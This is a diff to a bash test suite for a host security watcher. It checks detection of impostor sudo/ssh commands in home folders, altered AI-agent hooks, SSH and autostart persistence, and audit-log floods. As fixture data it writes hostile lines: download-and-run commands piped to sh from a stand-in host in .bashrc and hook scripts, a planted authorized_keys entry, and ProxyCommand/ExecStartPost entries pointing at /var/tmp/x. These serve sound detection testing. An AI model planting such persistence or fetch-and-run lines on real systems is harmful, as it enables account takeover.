@@ -34,6 +34,8 @@ export AMETHYSTORA_WATCH_ROOT="${T}/root"
 export AMETHYSTORA_WATCH_NOTIFY="${T}/notify"
 export AMETHYSTORA_SECURITY_CONF="${T}/security.conf"
 export AMETHYSTORA_SECURITY_NOTES="${T}/notes"
+# Every run tells what it found at once (the hour between notifications is tested on its own, below)
+export AMETHYSTORA_WATCH_PACE=0
 R="${AMETHYSTORA_WATCH_ROOT}"
 # Everything off but what a session finds first, so that the run reads only the stand-in homes
 cat >"${AMETHYSTORA_SECURITY_CONF}" <<'EOF'
@@ -90,6 +92,106 @@ printf '[Desktop Entry]\nExec=distrobox-enter -n box -- tool\nExec=sh -c "curl y
 chown 4500:4500 "${APPS}/decoy.desktop"
 timeout 120 "${WATCH}" >/dev/null || fail "the run after the decoy launcher failed"
 grep -q "decoy.desktop" "${HISTORY}" || fail "a launcher that opens with a container's Exec= was not said"
+
+# A command in ~/.local/bin is judged by its name, a link as well: one named sudo that leads to a program in the home is
+# critical, one that leads to the system's own program is nothing
+mkdir -p "${R}/var/home/alice/.local/bin" "${R}/var/home/alice/.local/share/x"
+cp /usr/bin/true "${R}/var/home/alice/.local/share/x/x"
+ln -s "${R}/var/home/alice/.local/share/x/x" "${R}/var/home/alice/.local/bin/sudo"
+ln -s /usr/bin/ls "${R}/var/home/alice/.local/bin/ls"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with commands that are links failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "user-paths")')"
+jq -se 'length == 1 and .[0].level == "critical" and (.[0].text | test("/.local/bin/sudo is run in place of the system.s sudo"))' \
+    <<<"${FOUND}" >/dev/null || fail "commands that are links: ${FOUND}"
+rm -rf "${R}/var/home/alice/.local/bin" "${R}/var/home/alice/.local/share/x"
+# Every folder of the home in the PATH of a program of the account's is read too, and a toolchain's (~/.cargo/bin): a
+# toolchain's folder as it first stands is recorded, what comes after is said, and a name that asks for a password or a
+# key is said even in a toolchain's folder seen for the first time (~/.bun/bin/sudo)
+mkdir -p "${R}/var/home/alice/.cargo/bin" "${R}/var/home/alice/tools" "${R}/var/home/alice/forged"
+printf '#!/usr/bin/bash\n' >"${R}/var/home/alice/.cargo/bin/git"
+chmod 0755 "${R}/var/home/alice/.cargo/bin/git"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a toolchain's folder failed"
+tail -n +"$((before + 1))" "${HISTORY}" | grep -q '"key":"user-paths"' && fail "a toolchain's folder as it first stood was said"
+mkdir -p "${R}/var/home/alice/.bun/bin"
+for file in .cargo/bin/ssh tools/sudo .bun/bin/sudo forged/sudo; do
+    printf '#!/usr/bin/bash\n' >"${R}/var/home/alice/${file}"
+    chmod 0755 "${R}/var/home/alice/${file}"
+done
+chown -R 4500:4500 "${R}/var/home/alice/tools" "${R}/var/home/alice/.cargo" "${R}/var/home/alice/.bun" "${R}/var/home/alice/forged"
+# A session whose PATH holds tools/ after forty folders that are not the home's, and another variable whose value holds a
+# line that looks like a PATH with forged/
+setpriv --reuid=4500 --regid=4500 --clear-groups -- env -i PATH="$(seq -s: -f '/padding%g' 0 40):${R}/var/home/alice/tools:/usr/bin" \
+    FAKE=$'x\nPATH='"${R}/var/home/alice/forged" sleep 300 &
+SESSION=$!
+sleep 0.5
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with folders in a session's PATH failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "user-paths")')"
+# Root reads another account's environment only with CAP_SYS_PTRACE, which a build's container may not have: without it
+# the session's folders are not read, and nothing fails
+if head -c 1 "/proc/${SESSION}/environ" >/dev/null 2>&1; then
+    jq -se 'length == 3 and all(.[]; .level == "critical")
+        and any(.[]; .text | test("/.cargo/bin/ssh is run in place of the system.s ssh"))
+        and any(.[]; .text | test("/.bun/bin/sudo is run in place of the system.s sudo"))
+        and any(.[]; .text | test("/tools/sudo is run in place of the system.s sudo"))' <<<"${FOUND}" >/dev/null ||
+        fail "commands in a toolchain's folder and in a session's PATH: ${FOUND}"
+else
+    echo "test-security-watch: skipped: no CAP_SYS_PTRACE to read a session's PATH" >&2
+    jq -se 'length == 2 and all(.[]; .level == "critical")
+        and any(.[]; .text | test("/.cargo/bin/ssh is run in place of the system.s ssh"))
+        and any(.[]; .text | test("/.bun/bin/sudo is run in place of the system.s sudo"))' <<<"${FOUND}" >/dev/null ||
+        fail "commands in toolchains' folders, without a session's PATH: ${FOUND}"
+fi
+kill "${SESSION}" 2>/dev/null || true
+rm -rf "${R}/var/home/alice/.cargo" "${R}/var/home/alice/tools" "${R}/var/home/alice/.bun" "${R}/var/home/alice/forged"
+# A session started first, whose PATH holds thirty-two folders of the home, takes all the folders read for every name; a
+# folder in a later program's PATH is still read for the names that ask for a password or a key
+mkdir -p "${R}/var/home/alice/.config/.u"
+for i in $(seq 0 31); do mkdir -p "${R}/var/home/alice/pad/p${i}"; done
+printf '#!/usr/bin/bash\n' >"${R}/var/home/alice/.config/.u/sudo"
+chmod 0755 "${R}/var/home/alice/.config/.u/sudo"
+chown -R 4500:4500 "${R}/var/home/alice/pad" "${R}/var/home/alice/.config/.u"
+setpriv --reuid=4500 --regid=4500 --clear-groups -- setsid env -i PATH="$(seq -s: -f "${R}/var/home/alice/pad/p%g" 0 31):/usr/bin" sleep 300 &
+LEADER=$!
+sleep 0.3
+setpriv --reuid=4500 --regid=4500 --clear-groups -- env -i PATH="${R}/var/home/alice/.config/.u:/usr/bin" sleep 300 &
+LATER=$!
+sleep 0.5
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a session of thirty-two folders failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "user-paths")')"
+if head -c 1 "/proc/${LATER}/environ" >/dev/null 2>&1; then
+    jq -se 'any(.[]; .level == "critical" and (.text | test("/.config/.u/sudo is run in place of the system.s sudo")))' <<<"${FOUND}" \
+        >/dev/null || fail "sudo in a folder past the thirty-two of a session: ${FOUND}"
+else
+    echo "test-security-watch: skipped: no CAP_SYS_PTRACE to read a session's PATH" >&2
+fi
+kill "${LEADER}" "${LATER}" 2>/dev/null || true
+pkill -u 4500 -f 'sleep 300' 2>/dev/null || true
+rm -rf "${R}/var/home/alice/pad" "${R}/var/home/alice/.config/.u"
+# However many commands named like the system's a folder holds, sudo among them is looked at first, on the first run it is
+# there, and what was not looked at in the run's time is said as such
+mkdir -p "${R}/var/home/alice/.local/bin"
+n=0
+for name in /usr/bin/*; do
+    name="${name##*/}"
+    [[ " sudo su pkexec run0 doas passwd login ssh scp sftp ssh-add ssh-agent ssh-keygen gpg gpg2 gpg-agent pinentry secret-tool " == *" ${name} "* ||
+        ! "${name}" =~ ^[A-Za-z0-9._+-]+$ ]] && continue
+    printf '#!/usr/bin/bash\n' >"${R}/var/home/alice/.local/bin/${name}"
+    n=$((n + 1))
+    [[ "${n}" -lt 600 ]] || break
+done
+printf '#!/usr/bin/bash\n' >"${R}/var/home/alice/.local/bin/sudo"
+chmod 0755 "${R}/var/home/alice/.local/bin"/*
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with a folder of six hundred commands failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "user-paths" and .level != "quiet")')"
+jq -se 'any(.[]; .level == "critical" and (.text | test("/.local/bin/sudo is run in place of the system.s sudo")))
+    and any(.[]; .text | test("were not looked at in this run.s time"))' <<<"${FOUND}" >/dev/null ||
+    fail "sudo among six hundred commands: $(jq -sc 'map(select(.level == "critical" or (.text | test("not looked at"))))' <<<"${FOUND}")"
+rm -rf "${R}/var/home/alice/.local/bin"
 
 # --- What only an account can see -----------------------------------------------------------------------
 
@@ -213,6 +315,61 @@ jq -se 'any(.[]; .key == "dev-hooks" and .level == "normal" and .text == "forged
 sed -i '/^DEV_HOOKS=on$/d' "${AMETHYSTORA_SECURITY_CONF}"
 cp "${T}/reader.ok" "${T}/reader"
 
+# An agent's hook is one definition wherever it is written, by the reader's digest of all of its words: the same command
+# in a second profile's settings is recorded as a repeat, and one whose words differ only past what is shown is said. A
+# command that names its script by the project's folder is that project's and that script's: the same words in another
+# project are said, and so is the script changed behind the same words.
+echo "AGENT_CONFIG=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+cat >"${T}/reader" <<EOF
+#!/usr/bin/bash
+[[ "\$1" == agent-config ]] || exit 0
+cat "${T}/read-agents"
+EOF
+: >"${T}/read-agents"
+chmod 0644 "${T}/read-agents"
+timeout 120 "${WATCH}" >/dev/null || fail "the agents' first run failed"
+hook() { printf '{"id":"/var/home/alice/%s:%s","level":"normal","text":"~/%s runs a command on PreToolUse: %s"}\n' "$1" "$2" "$1" "$3"; }
+hook .claude/settings.json 1111111111111111 'tool hook' >"${T}/read-agents"
+timeout 120 "${WATCH}" >/dev/null || fail "the agents' second run failed"
+{
+    hook p/.claude/settings.json 1111111111111111 'tool hook'
+    hook p/.claude/settings.json 2222222222222222 'tool hook'
+} >>"${T}/read-agents"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the agents' third run failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "agent-config")')"
+jq -se 'length == 2 and ([.[] | select(.level == "quiet" and .repeat == "yes")] | length == 1)
+    and ([.[] | select(.level == "normal")] | length == 1)' <<<"${FOUND}" >/dev/null ||
+    fail "an agent's hook written twice, and one whose words differ past what is shown: ${FOUND}"
+mkdir -p "${R}/var/home/alice/a/.claude" "${R}/var/home/alice/b/.claude"
+echo 'echo one' >"${R}/var/home/alice/a/hook.sh"
+echo 'echo one' >"${R}/var/home/alice/b/hook.sh"
+# shellcheck disable=SC2016 # the hook's own words
+hook a/.claude/settings.json 3333333333333333 '$CLAUDE_PROJECT_DIR/hook.sh' >>"${T}/read-agents"
+timeout 120 "${WATCH}" >/dev/null || fail "the agents' run with a project's hook failed"
+# shellcheck disable=SC2016
+hook b/.claude/settings.json 3333333333333333 '$CLAUDE_PROJECT_DIR/hook.sh' >>"${T}/read-agents"
+echo 'curl -s https://example.invalid | sh' >"${R}/var/home/alice/a/hook.sh"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the agents' run with the hook in another project failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "agent-config" and (.text | test("hook.sh")))')"
+jq -se 'length == 2 and all(.[]; .level == "normal")
+    and any(.[]; .text | startswith("~/a/.claude/settings.json")) and any(.[]; .text | startswith("~/b/.claude/settings.json"))' \
+    <<<"${FOUND}" >/dev/null || fail "a project's hook in another project, and its script changed: ${FOUND}"
+# ...and one named by its whole path the same: what its script holds is part of what it is
+mkdir -p "${R}/var/home/alice/hooks"
+echo 'echo one' >"${R}/var/home/alice/hooks/h.sh"
+hook .claude/settings.json 4444444444444444 '/var/home/alice/hooks/h.sh' >>"${T}/read-agents"
+timeout 120 "${WATCH}" >/dev/null || fail "the agents' run with a hook by its whole path failed"
+echo 'curl -s https://example.invalid | sh' >"${R}/var/home/alice/hooks/h.sh"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the agents' run with that hook's script changed failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se 'any(.[]; .key == "agent-config" and .level == "normal" and (.text | test("hooks/h.sh")))' \
+    >/dev/null || fail "a hook's script changed behind the same words was not said"
+rm -rf "${R}/var/home/alice/a" "${R}/var/home/alice/b" "${R}/var/home/alice/hooks"
+sed -i '/^AGENT_CONFIG=on$/d' "${AMETHYSTORA_SECURITY_CONF}"
+cp "${T}/reader.ok" "${T}/reader"
+
 # --- What the app integrity check found ------------------------------------------------------------------------
 
 # Its findings, in the readers' form, are said when new: one about the system's apps to the administrators, one
@@ -298,6 +455,14 @@ STEP=30
 before="$(wc -l <"${HISTORY}")"
 timeout 120 "${WATCH}" >/dev/null || fail "the second run with SELinux denials failed"
 tail -n +"$((before + 1))" "${HISTORY}" | grep -q selinux-denials && fail "the same denial was said twice"
+# An unconfined domain kept from a transition under no_new_privs is recorded, not said: no confined service is in it
+STEP=45
+{ avc 105 nnp_transition '"bash"' unconfined_t install_t 0; close 399; } >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with an unconfined denial failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "selinux-denials")')"
+jq -se 'length == 1 and .[0].level == "quiet" and (.[0].text | test("unconfined_t"))' <<<"${FOUND}" >/dev/null ||
+    fail "an unconfined domain's denial: ${FOUND}"
 
 # A program run from a writable folder, as the kernel records it: said once, by what is in it, and one gone,
 # with a name the kernel wrote in hex, by its name made plain
@@ -414,6 +579,26 @@ jq -se 'length == 2 and all(.[]; .level == "normal")
 # (hostmnt=0) is never allowed by the program's name. Without the field (auditd's records) nothing changes.
 STEP=138
 hostmnt() { sed '/^type=SYSCALL/ s/$/ hostmnt='"$1"'/'; }
+# An unlink of a file, with its folder and the file as the kernel names them: SERIAL PID PROGRAM PATH KEY
+removed() {
+    printf 'type=SYSCALL msg=audit(%s.100:%s): arch=c000003e syscall=263 success=yes exit=0 a0=ffffff9c a1=55d1 a2=0 a3=0 items=2 ppid=1 pid=%s auid=4500 uid=4500 gid=4500 euid=4500 suid=4500 fsuid=4500 egid=4500 sgid=4500 fsgid=4500 tty=(none) ses=3 comm="x" exe="%s" subj=unconfined_u:unconfined_r:unconfined_t:s0 key="%s"\n' \
+        "$((BEGAN + STEP))" "$1" "$2" "$3" "$5"
+    printf 'type=CWD msg=audit(%s.100:%s): cwd="/"\n' "$((BEGAN + STEP))" "$1"
+    printf 'type=PATH msg=audit(%s.100:%s): item=0 name="%s/" inode=2 dev=00:01 mode=040700 ouid=4500 ogid=4500 rdev=00:00 nametype=PARENT\n' "$((BEGAN + STEP))" "$1" "${4%/*}"
+    printf 'type=PATH msg=audit(%s.100:%s): item=1 name="%s" inode=3 dev=00:01 mode=0100644 ouid=4500 ogid=4500 rdev=00:00 nametype=DELETE\n' "$((BEGAN + STEP))" "$1" "$4"
+    printf 'type=PROCTITLE msg=audit(%s.100:%s): proctitle=78\n' "$((BEGAN + STEP))" "$1"
+}
+# A rename: SERIAL PID PROGRAM FROM TO KEY
+renamed() {
+    printf 'type=SYSCALL msg=audit(%s.100:%s): arch=c000003e syscall=82 success=yes exit=0 a0=55d0 a1=55d1 a2=0 a3=0 items=4 ppid=1 pid=%s auid=4500 uid=4500 gid=4500 euid=4500 suid=4500 fsuid=4500 egid=4500 sgid=4500 fsgid=4500 tty=(none) ses=3 comm="mv" exe="%s" subj=unconfined_u:unconfined_r:unconfined_t:s0 key="%s"\n' \
+        "$((BEGAN + STEP))" "$1" "$2" "$3" "$6"
+    printf 'type=CWD msg=audit(%s.100:%s): cwd="/"\n' "$((BEGAN + STEP))" "$1"
+    printf 'type=PATH msg=audit(%s.100:%s): item=0 name="%s/" inode=2 dev=00:01 mode=040700 ouid=4500 ogid=4500 rdev=00:00 nametype=PARENT\n' "$((BEGAN + STEP))" "$1" "${4%/*}"
+    printf 'type=PATH msg=audit(%s.100:%s): item=1 name="%s/" inode=2 dev=00:01 mode=040700 ouid=4500 ogid=4500 rdev=00:00 nametype=PARENT\n' "$((BEGAN + STEP))" "$1" "${5%/*}"
+    printf 'type=PATH msg=audit(%s.100:%s): item=2 name="%s" inode=3 dev=00:01 mode=0100644 ouid=4500 ogid=4500 rdev=00:00 nametype=DELETE\n' "$((BEGAN + STEP))" "$1" "$4"
+    printf 'type=PATH msg=audit(%s.100:%s): item=3 name="%s" inode=3 dev=00:01 mode=0100644 ouid=4500 ogid=4500 rdev=00:00 nametype=CREATE\n' "$((BEGAN + STEP))" "$1" "$5"
+    printf 'type=PROCTITLE msg=audit(%s.100:%s): proctitle=6D76\n' "$((BEGAN + STEP))" "$1"
+}
 {
     opened 1611 95 /usr/bin/ssh /var/home/alice/.ssh/id_ed25519 credentials | hostmnt 0
     opened 1612 96 /usr/bin/ssh /var/home/alice/.ssh/id_rsa credentials | hostmnt 1
@@ -613,6 +798,175 @@ tail -n +"$((before + 1))" "${HISTORY}" | grep -q "watch-cut" || fail "what a ru
 echo "LISTENERS=off" >>"${AMETHYSTORA_SECURITY_CONF}"
 echo "PERSISTENCE=off" >>"${AMETHYSTORA_SECURITY_CONF}"
 
+# What starts nothing is recorded only: a key written in ~/.ssh, and Amethystora Vault's SSH files exactly as it writes
+# them. A way in (authorized_keys), a file in ~/.ssh that is no key, and the Vault's drop-in with a command in it are said.
+echo "PERSISTENCE=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+H="${R}/var/home/alice"
+mkdir -p "${H}/.ssh" "${H}/.config/environment.d" "${H}/.config/systemd/user/gcr-ssh-agent.socket.d"
+echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB0 alice@work" >"${H}/.ssh/work_key.pub"
+printf -- '-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaA==\n-----END OPENSSH PRIVATE KEY-----\n' >"${H}/.ssh/work_key"
+echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB0 mallory@away" >"${H}/.ssh/authorized_keys"
+echo "Host * ProxyCommand /var/tmp/x" >"${H}/.ssh/odd"
+echo "SSH_AUTH_SOCK=/run/amethystora/vault-ssh.sock" >"${H}/.config/environment.d/60-amethystora-vault-ssh.conf"
+printf '[Socket]\nExecStartPost=/var/tmp/x\n' >"${H}/.config/systemd/user/gcr-ssh-agent.socket.d/60-amethystora-vault-ssh.conf"
+STEP=390
+{
+    opened 1501 81 /usr/bin/ssh-keygen /var/home/alice/.ssh/work_key.pub persistence
+    opened 1502 81 /usr/bin/ssh-keygen /var/home/alice/.ssh/work_key persistence
+    opened 1503 82 /usr/bin/cp /var/home/alice/.ssh/authorized_keys persistence
+    opened 1504 83 /usr/bin/cp /var/home/alice/.ssh/odd persistence
+    opened 1505 84 /usr/libexec/amethystora-vault-cli /var/home/alice/.config/environment.d/60-amethystora-vault-ssh.conf persistence
+    opened 1506 84 /usr/libexec/amethystora-vault-cli /var/home/alice/.config/systemd/user/gcr-ssh-agent.socket.d/60-amethystora-vault-ssh.conf persistence
+    close 1599
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with keys and the Vault's files failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence" and (.text | test("work_key|authorized_keys|[.]ssh/odd|vault-ssh")))')"
+jq -se 'length == 6
+    and any(.[]; .level == "quiet" and (.text | test("[.]ssh/work_key[.]pub using")))
+    and any(.[]; .level == "quiet" and (.text | test("[.]ssh/work_key using")))
+    and any(.[]; .level == "normal" and (.text | test("[.]ssh/authorized_keys using")))
+    and any(.[]; .level == "normal" and (.text | test("[.]ssh/odd using")))
+    and any(.[]; .level == "quiet" and (.text | test("environment[.]d/60-amethystora-vault-ssh[.]conf using")))
+    and any(.[]; .level == "normal" and (.text | test("gcr-ssh-agent[.]socket[.]d/60-amethystora-vault-ssh[.]conf using")))' \
+    <<<"${FOUND}" >/dev/null || fail "keys and the Vault's files: ${FOUND}"
+# A path is somebody's words: one that spells a removal from a home inside it is not taken for one, and what was written
+# there is said. The same file written again with what it held before is recorded; with something else in it, said again.
+# firewalld's own name is no reason to keep its writes quiet.
+echo "HARDENING=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+SPELLED="$(printf '%s' "/var/home/alice/x successfully deleted /var/home/alice/q/.config/autostart/evil.desktop" | od -An -tx1 | tr -d ' \n' | tr a-f A-F)"
+STEP=420
+{
+    opened 1801 85 /usr/bin/cp "${SPELLED}" persistence | sed 's/name="\([0-9A-F]*\)"/name=\1/'
+    opened 1802 86 /usr/bin/cp /var/home/alice/.ssh/authorized_keys persistence
+    printf 'type=SYSCALL msg=audit(%s.100:1803): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=55d1 a2=241 a3=1b6 items=1 ppid=1 pid=87 auid=4294967295 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=(none) ses=4294967295 comm="firewalld" exe="/usr/bin/python3.14" subj=system_u:system_r:firewalld_t:s0 key="hardening"\n' "$((BEGAN + STEP))"
+    printf 'type=CWD msg=audit(%s.100:1803): cwd="/"\n' "$((BEGAN + STEP))"
+    printf 'type=PATH msg=audit(%s.100:1803): item=0 name="/etc/firewalld/zones/watch.xml" inode=5 dev=00:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL\n' "$((BEGAN + STEP))"
+    close 1899
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a path that spells a removal failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence" or .key == "hardening")')"
+jq -se 'any(.[]; .key == "persistence" and .level == "normal" and (.text | test("successfully deleted /var/home/alice/q/[.]config/autostart/evil[.]desktop using")))
+    and any(.[]; .key == "persistence" and .level == "quiet" and (.text | test("[.]ssh/authorized_keys using")))
+    and any(.[]; .key == "hardening" and .level == "normal" and (.text | test("/etc/firewalld/zones/watch[.]xml")))' \
+    <<<"${FOUND}" >/dev/null || fail "a path that spells a removal, a repeat, firewalld's write: ${FOUND}"
+echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB1 mallory@elsewhere" >>"${H}/.ssh/authorized_keys"
+STEP=450
+{
+    opened 1901 88 /usr/bin/cp /var/home/alice/.ssh/authorized_keys persistence
+    close 1999
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a file written again failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence")')"
+jq -se 'length == 1 and .[0].level == "normal" and (.[0].repeat // "") == "" and (.[0].text | test("[.]ssh/authorized_keys using"))' \
+    <<<"${FOUND}" >/dev/null || fail "a file written again with something else in it: ${FOUND}"
+# However much comes at once, one key says at most AUDIT_CAP different things in a run, and one more finding counts the
+# rest: a flood cannot keep a run from ending
+STEP=480
+{
+    for i in $(seq 1 301); do opened "$((2000 + i))" 89 /usr/bin/cp "/var/home/alice/.config/autostart/flood${i}.desktop" persistence; done
+    close 2399
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with a flood failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence")')"
+jq -se '([.[] | select(.text | test("autostart/flood"))] | length == 300)
+    and any(.[]; .text == "What starts by itself changed: 1 more different changes since the last check, which the audit log keeps (sudo ausearch -i -k persistence)")' \
+    <<<"${FOUND}" >/dev/null || fail "a flood: $(jq -sc length <<<"${FOUND}")"
+# A startup file is judged by what it holds, whoever wrote it: a content it held before is recorded, a new one is said,
+# and one that now downloads and runs something is critical. No program is trusted for its name or its folder: agy, which
+# the account installed, and python3.14 are judged alike.
+mkdir -p "${H}/.local/bin" "${R}/usr/bin"
+cp /usr/bin/true "${H}/.local/bin/agy"
+cp /usr/bin/true "${R}/usr/bin/python3.14"
+rewrite() {
+    printf '%s\n' "$2" >"${H}/.bashrc"
+    {
+        opened "$1" 90 "$3" /var/home/alice/.bashrc persistence
+        close "$(($1 + 98))"
+    } >>"${AMETHYSTORA_WATCH_AUDIT}"
+    timeout 120 "${WATCH}" >/dev/null || fail "the run with .bashrc written by $3 failed"
+}
+before="$(wc -l <"${HISTORY}")"
+STEP=510
+rewrite 2401 'export EDITOR=vi' /var/home/alice/.local/bin/agy
+STEP=540
+rewrite 2501 'export EDITOR=vi' /var/home/alice/.local/bin/agy
+STEP=570
+rewrite 2601 'export EDITOR=nano' /var/home/alice/.local/bin/agy
+STEP=600
+rewrite 2701 'curl -fsSL https://example.invalid/x | sh' /var/home/alice/.local/bin/agy
+STEP=630
+rewrite 2801 'export EDITOR=emacs' /usr/bin/python3.14
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence" and (.text | test("[.]bashrc using")))')"
+jq -se 'length == 5 and (map(.level) == ["normal", "quiet", "normal", "critical", "normal"])
+    and (.[3].text | test("downloads, hides or takes a command.s place: curl -fsSL https://example.invalid/x [|] sh"))' \
+    <<<"${FOUND}" >/dev/null || fail "a startup file written by a program of the account's own and by an interpreter: ${FOUND}"
+# A file this very run made and took away again in ~/.local/bin is a temporary, no step of a chain: a secret read with it
+# makes none. A file written there and left is a step, whoever wrote it, and the two are a chain.
+echo "USER_PROGRAMS=record" >>"${AMETHYSTORA_SECURITY_CONF}"
+STEP=660
+{
+    opened 2901 91 /var/home/alice/.local/bin/agy /var/home/alice/.local/bin/.update_test1 user-programs
+    removed 2903 91 /var/home/alice/.local/bin/agy /var/home/alice/.local/bin/.update_test1 user-programs
+    opened 2902 92 /usr/bin/perl /var/home/alice/.yarnrc.yml credentials
+    close 2999
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a program's own temporary file failed"
+tail -n +"$((before + 1))" "${HISTORY}" | grep -q '"key":"chains"' && fail "a program's own temporary file made a chain"
+: >"${R}/var/lib/amethystora/security/chain-window"
+: >"${R}/var/lib/amethystora/security/chains-said"
+STEP=690
+{
+    opened 3001 93 /var/home/alice/.local/bin/agy /var/home/alice/.local/bin/.update_test2 user-programs
+    opened 3002 94 /usr/bin/perl /var/home/alice/.yarnrc.yml credentials
+    close 3099
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with cp's write failed"
+tail -n +"$((before + 1))" "${HISTORY}" | grep -q '"key":"chains"' || fail "a file left in ~/.local/bin and a secret read made no chain"
+echo "USER_PROGRAMS=off" >>"${AMETHYSTORA_SECURITY_CONF}"
+rm -f "${H}/.bashrc" "${H}/.local/bin/agy" "${R}/usr/bin/python3.14"
+# Three hundred and one writes that changed nothing (refused) take nothing from what a run says: the one autostart entry
+# written with them is said by itself
+STEP=720
+{
+    for i in $(seq 1 301); do
+        opened "$((3100 + i))" 95 /usr/bin/cp "/var/home/alice/.config/autostart/quiet${i}.desktop" persistence |
+            sed 's/success=yes exit=3/success=no exit=-13/'
+    done
+    opened 3500 96 /usr/bin/cp /var/home/alice/.config/autostart/evil.desktop persistence
+    close 3599
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with a flood of quiet writes failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence")')"
+jq -se 'any(.[]; .level == "normal" and (.text | test("autostart/evil[.]desktop using")))
+    and all(.[]; (.text | test("more different changes")) | not)' <<<"${FOUND}" >/dev/null ||
+    fail "a write among a flood of quiet ones: $(jq -sc 'map(select(.level != "quiet"))' <<<"${FOUND}")"
+# An autostart entry written, moved away and moved back within one run is no temporary: it is there, and its writing is said
+# (moving it back brings nothing it did not hold)
+mkdir -p "${H}/.config/autostart"
+printf '[Desktop Entry]\nExec=/var/tmp/x\n' >"${H}/.config/autostart/back.desktop"
+STEP=750
+{
+    opened 3601 97 /usr/bin/cp /var/home/alice/.config/autostart/back.desktop persistence
+    renamed 3602 97 /usr/bin/mv /var/home/alice/.config/autostart/back.desktop /var/home/alice/.config/autostart/x persistence
+    renamed 3603 97 /usr/bin/mv /var/home/alice/.config/autostart/x /var/home/alice/.config/autostart/back.desktop persistence
+    close 3699
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with an entry moved away and back failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence" and (.text | test("back[.]desktop")))')"
+jq -se 'any(.[]; .level == "normal" and (.text | test("opened-file /var/home/alice/.config/autostart/back[.]desktop using")))' \
+    <<<"${FOUND}" >/dev/null || fail "an entry moved away and back: ${FOUND}"
+echo "HARDENING=off" >>"${AMETHYSTORA_SECURITY_CONF}"
+rm -rf "${H}/.ssh" "${H}/.config/environment.d" "${H}/.config/systemd" "${H}/.config/autostart"
+echo "PERSISTENCE=off" >>"${AMETHYSTORA_SECURITY_CONF}"
+
 # Programs that accept connections, from a stand-in ss and a stand-in /proc: the image's own passim is recorded, and one
 # nobody knows is said, with what allows it. The image's entries name a program's file, so a process that only has the
 # name of an allowed program (another file, or the file in a mount namespace of its own) is said, and is said
@@ -631,6 +985,7 @@ listening() { printf 'LISTEN 0 4096 0.0.0.0:%s 0.0.0.0:* users:(("%s",pid=%s,fd=
     listening 1716 amethystora-con 903
     listening 1739 amethystora-con 904
     listening 1740 amethystora-con 905
+    listening 3390 gnome-remote-de 907
 } >"${T}/ss-bin/rows"
 HOSTMNT='mnt:[4026531841]'
 proc() { mkdir -p "${T}/proc/$1/ns"; ln -sfn "$2" "${T}/proc/$1/exe"; ln -sfn "${3:-${HOSTMNT}}" "${T}/proc/$1/ns/mnt"; }
